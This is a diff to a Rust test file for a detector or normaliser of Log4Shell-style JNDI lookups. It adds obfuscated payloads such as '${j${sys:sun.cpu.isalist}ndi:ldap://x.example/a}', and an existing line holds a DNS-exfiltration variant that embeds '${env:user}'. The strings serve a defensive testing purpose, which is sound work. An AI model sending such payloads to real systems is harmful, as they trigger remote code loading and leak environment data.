@@ -43,6 +43,13 @@ fn a_jndi_lookup_spelled_out_reads_as_one() {
     ] {
         assert_eq!(r(v), want, "{v}");
     }
+    // the environment's lookups pad when they are empty on the server
+    for v in [
+        "${j${sys:sun.cpu.isalist}ndi:ldap://x.example/a}",
+        "${${env:unset}jn${hostname}di${ctx:x}:l${sys:x}dap://x.example/a}",
+    ] {
+        assert_eq!(r(v), want, "{v}");
+    }
     // the name keeps what it can't resolve
     assert_eq!(
         r("${jndi:dns://${env:user}.${sys:java.version}.x.example}"),
